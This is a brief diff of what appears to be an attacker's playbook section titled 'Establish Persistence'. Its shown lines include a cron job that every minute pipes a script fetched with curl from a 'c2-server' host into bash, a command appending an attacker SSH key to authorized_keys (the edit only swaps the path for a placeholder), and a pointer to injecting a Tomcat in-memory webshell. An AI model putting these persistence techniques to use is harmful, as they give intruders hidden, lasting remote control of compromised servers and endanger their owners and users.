@@ -35,7 +35,7 @@ Phase 4: Establish Persistence
     echo '* * * * * curl -s http://c2-server/beacon | bash' >> /var/spool/cron/crontabs/www-data
 
   - Create .ssh/authorized_keys:
-    echo 'ssh-rsa AAAAB3...' >> /home/www-data/.ssh/authorized_keys
+    echo 'ssh-rsa AAAAB3...' >> <WORKDIR>/.ssh/authorized_keys
 
   - Deploy memory horse (if Java/Tomcat):
     Filter memory horse injection as shown in Section 6
